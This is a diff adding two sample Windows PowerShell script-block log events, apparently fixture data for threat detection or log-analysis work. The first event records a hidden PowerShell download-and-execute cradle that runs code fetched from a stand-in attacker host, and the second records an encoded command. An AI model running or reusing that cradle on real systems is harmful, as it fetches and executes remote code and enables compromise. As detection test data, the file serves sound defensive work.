@@ -1,0 +1,2 @@
+{"TimeCreated": "2026-07-30T10:00:00Z", "Computer": "FIN-PC01", "EventID": 4104, "Level": "Warning", "Provider": "Microsoft-Windows-PowerShell", "Message": "powershell.exe -NoP -W Hidden -Command Invoke-Expression (New-Object Net.WebClient).DownloadString('http://malicious.example/payload.ps1')", "TargetUserName": "jdoe"}
+{"TimeCreated": "2026-07-30T10:05:00Z", "Computer": "FIN-PC01", "EventID": 4104, "Level": "Warning", "Provider": "Microsoft-Windows-PowerShell", "Message": "powershell.exe -EncodedCommand SQBFAFgA", "TargetUserName": "jdoe"}
